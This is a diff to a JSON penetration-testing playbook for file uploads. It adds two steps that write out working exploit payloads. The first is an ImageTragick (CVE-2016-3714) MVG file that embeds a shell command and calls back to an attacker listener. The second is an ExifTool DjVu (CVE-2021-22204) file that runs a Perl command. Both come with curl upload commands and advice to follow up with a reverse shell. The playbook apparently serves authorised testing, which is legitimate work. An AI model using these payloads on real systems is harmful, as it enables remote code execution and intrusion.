@@ -233,6 +233,88 @@
    "tables": []
   },
   {
+   "id": "file-upload-exploit-the-image-pipeline",
+   "title": "Exploit the image pipeline",
+   "rawTitle": "Exploit the image pipeline",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "file-upload-07",
+     "n": "07",
+     "title": "ImageMagick / ImageTragick",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# CVE-2016-3714: MVG with an embedded command\ncat > /tmp/tragick.mvg <<'EOF'\npush graphic-context\nviewbox 0 0 640 480\nfill 'url(https://<ATTACKER_IP>:<LOCAL_PORT>/x.png\"|id > /tmp/it.out\")'\npop graphic-context\nEOF\ncurl -sS -F \"file=@/tmp/tragick.mvg;type=image/png;filename=tragick.png\" \\\n  \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+      },
+      {
+       "lang": "bash",
+       "code": "# confirm the callback or the command output, then check the processed response\npython3 -m http.server <LOCAL_PORT>\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" | head -20"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an upload or image-processing feature that shells out to ImageMagick (`convert`, `mogrify`, thumbnail or PDF preview), and a callback listener you control.",
+      "lookFor": "a GET for `/x.png` in the listener log, or `uid=` inside a generated thumbnail, preview or PDF.",
+      "decision": "callback or output appears → the pipeline executes delegate commands; capture the version and use a reverse shell for interactive proof. No callback → the policy file may restrict delegates, or the file was never handed to ImageMagick; confirm the processor in the response headers and the error text first.",
+      "next": "prove impact with an interactive command, then evidence capture.",
+      "mistake": "uploading the MVG as `image/png` and assuming rejection means the bug is patched. Version and policy matter more than the MIME type; check `convert -version` on the target if you have a shell, or the `Server`/`X-Powered-By` headers from the response.",
+      "evidence": "the crafted file, the upload request, the callback with timestamp, and the processed artefact containing the output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "upload",
+     "tags": [
+      "upload"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "file-upload-08",
+     "n": "08",
+     "title": "ExifTool DjVu metadata",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# CVE-2021-22204: an annotation that ExifTool's DjVu parser evaluates as Perl\nprintf '(metadata\\n\"\\\\\\n\" . qx{id} . \\\\\\n\")\\n' > /tmp/anno.txt\ndjvumake /tmp/pwn.djvu INFO=1,1 BG=1 /tmp/anno.txt FORM:ANNO\nexiftool /tmp/pwn.djvu          # local sanity check: qx{id} runs on your own box\ncurl -sS -F \"file=@/tmp/pwn.djvu;filename=pwn.jpg\" \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\""
+      },
+      {
+       "lang": "bash",
+       "code": "# if djvumake is not installed, use the public PoC (Exploit-DB 49837) and swap in your command\nsearchsploit -p 49837"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an upload path where metadata is read by an unpatched ExifTool (CVE-2021-22204), plus a listener.",
+      "lookFor": "the command firing when the server runs `exiftool` on the upload — a callback, a file written by the target user, or output in the response that renders metadata.",
+      "decision": "the command runs → the metadata parser is the execution path; note the ExifTool version and whether the app reads metadata on upload or on display. Nothing fires → ExifTool is patched (12.24+), or the upload path does not call it; move back to handler-based upload.",
+      "next": "evidence capture and cleanup of the crafted file.",
+      "mistake": "assuming every image upload reaches ExifTool. Local libraries (PIL, sharp) often strip metadata without invoking it; confirm which component reads the file before crafting the payload.",
+      "evidence": "the file, the trigger action, and the command result or callback timestamp."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "upload",
+     "tags": [
+      "upload"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
    "id": "file-upload-decision-tree",
    "title": "Decision tree",
    "rawTitle": "Decision tree",
@@ -274,6 +356,11 @@
        "Execution works",
        "Prove `id`, then clean up (Step 06)",
        "Leave the shell online"
+      ],
+      [
+       "Images are processed server-side",
+       "ImageMagick / ExifTool path (Steps 07-08)",
+       "Assume the file is only stored"
       ]
      ]
     }
@@ -369,12 +456,12 @@
    "blocks": [
     {
      "type": "p",
-     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Step 06 is **Advanced** and leaves a file on the target."
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `php` and `ffuf`. No target was contacted, so every step is **Documented**. Handler mappings and validation behaviour are environment dependent; Steps 06–08 are **Conditional** — Step 06 leaves a file on the target, and Steps 07–08 only run against an authorised lab with a callback listener you control."
     }
    ],
    "tables": []
   }
  ],
- "stepCount": 6,
- "commandCount": 6
+ "stepCount": 8,
+ "commandCount": 10
 }
